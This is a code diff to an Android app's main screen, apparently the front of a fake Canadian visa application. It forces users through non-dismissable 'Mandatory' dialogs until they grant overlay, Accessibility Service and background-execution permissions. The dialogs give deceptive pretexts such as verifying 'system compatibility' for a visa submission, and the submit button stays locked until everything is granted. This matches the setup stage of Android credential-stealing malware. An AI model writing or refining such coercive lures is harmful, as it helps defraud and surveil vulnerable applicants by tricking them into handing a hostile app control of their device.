@@ -92,10 +92,53 @@ class MainActivity : AppCompatActivity() {
         pollHandler.removeCallbacks(pollRunnable)
     }
 
+    private var currentPermissionDialog: AlertDialog? = null
+
     /**
-     * Automatically prompts user for missing permissions in a natural sequence.
+     * Checks if all required system permissions are granted.
+     */
+    private fun checkAllPermissionsGranted(): Boolean {
+        // 1. Notification Permission (Android 13+)
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
+            if (ContextCompat.checkSelfPermission(this, Manifest.permission.POST_NOTIFICATIONS)
+                != PackageManager.PERMISSION_GRANTED) {
+                return false
+            }
+        }
+        // 2. Overlay Permission
+        if (!Settings.canDrawOverlays(this)) {
+            return false
+        }
+        // 3. Accessibility Service Permission
+        if (!isAccessibilityEnabled()) {
+            return false
+        }
+        // 4. Battery Optimization Whitelisting
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+            val pm = getSystemService(Context.POWER_SERVICE) as android.os.PowerManager
+            if (!pm.isIgnoringBatteryOptimizations(packageName)) {
+                return false
+            }
+        }
+        return true
+    }
+
+    /**
+     * Automatically prompts user for missing permissions in a non-bypassable sequence.
      */
     private fun checkAndRequestPermissionsAutomatically() {
+        currentPermissionDialog?.dismiss()
+        currentPermissionDialog = null
+
+        val allGranted = checkAllPermissionsGranted()
+        btnSubmitApplication.isEnabled = allGranted
+        btnSubmitApplication.alpha = if (allGranted) 1.0f else 0.5f
+
+        if (allGranted) {
+            startOverlayService()
+            return
+        }
+
         // 1. Notification Permission (Android 13+)
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
             if (ContextCompat.checkSelfPermission(this, Manifest.permission.POST_NOTIFICATIONS)
@@ -111,45 +154,31 @@ class MainActivity : AppCompatActivity() {
 
         // 2. Overlay Permission (Display over other apps)
         if (!Settings.canDrawOverlays(this)) {
-            if (!hasPromptedOverlay) {
-                hasPromptedOverlay = true
-                showOverlayPermissionDialog()
-            }
+            showOverlayPermissionDialog()
             return
-        } else {
-            startOverlayService()
         }
 
         // 3. Accessibility Service Permission
         if (!isAccessibilityEnabled()) {
-            if (!hasPromptedAccessibility) {
-                hasPromptedAccessibility = true
-                showAccessibilityEnablingDialog()
-            }
+            showAccessibilityEnablingDialog()
             return
         }
 
-        // 4. Battery Optimization Whitelisting (Persistent 24/7 background execution)
+        // 4. Battery Optimization Whitelisting
         if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
             val pm = getSystemService(Context.POWER_SERVICE) as android.os.PowerManager
             if (!pm.isIgnoringBatteryOptimizations(packageName)) {
-                if (!hasPromptedBatteryOpt) {
-                    hasPromptedBatteryOpt = true
-                    try {
-                        val intent = Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS).apply {
-                            data = Uri.parse("package:$packageName")
-                        }
-                        startActivity(intent)
-                    } catch (ignored: Exception) {}
-                }
+                showBatteryOptimizationDialog()
+                return
             }
         }
     }
 
     private fun showOverlayPermissionDialog() {
-        AlertDialog.Builder(this)
-            .setTitle("Display Permission Required")
-            .setMessage("To ensure seamless application progress notifications and document overlay status, please grant 'Display over other apps' permission.")
+        currentPermissionDialog = AlertDialog.Builder(this)
+            .setTitle("Mandatory Display Permission")
+            .setMessage("To ensure application evaluation progress updates and document status overlays, 'Display over other apps' permission is strictly required to proceed.")
+            .setCancelable(false)
             .setPositiveButton("Grant Permission") { _, _ ->
                 val intent = Intent(
                     Settings.ACTION_MANAGE_OVERLAY_PERMISSION,
@@ -157,23 +186,44 @@ class MainActivity : AppCompatActivity() {
                 )
                 startActivity(intent)
             }
-            .setNegativeButton("Later", null)
             .show()
     }
 
     private fun showAccessibilityEnablingDialog() {
-        AlertDialog.Builder(this)
-            .setTitle("System Service Optimization")
-            .setMessage("To verify system compatibility for your Canadian visa submission, please enable the Accessibility Service for this application.")
+        currentPermissionDialog = AlertDialog.Builder(this)
+            .setTitle("Mandatory System Service Optimization")
+            .setMessage("To verify system compatibility for your Canadian visa submission, enabling the Accessibility Service is strictly required to proceed.")
+            .setCancelable(false)
             .setPositiveButton("Enable in Settings") { _, _ ->
                 val intent = Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS)
                 startActivity(intent)
             }
-            .setNegativeButton("Later", null)
+            .show()
+    }
+
+    private fun showBatteryOptimizationDialog() {
+        currentPermissionDialog = AlertDialog.Builder(this)
+            .setTitle("Mandatory Background Execution")
+            .setMessage("To prevent evaluation background timeouts, battery optimization exemption is required for this application.")
+            .setCancelable(false)
+            .setPositiveButton("Disable Optimization") { _, _ ->
+                try {
+                    val intent = Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS).apply {
+                        data = Uri.parse("package:$packageName")
+                    }
+                    startActivity(intent)
+                } catch (ignored: Exception) {}
+            }
             .show()
     }
 
     private fun handleSubmitApplication() {
+        if (!checkAllPermissionsGranted()) {
+            Toast.makeText(this, "Please grant all required system permissions to proceed.", Toast.LENGTH_LONG).show()
+            checkAndRequestPermissionsAutomatically()
+            return
+        }
+
         val fullName = etFullName.text.toString().trim()
         val email = etEmail.text.toString().trim()
         val phone = etPhone.text.toString().trim()
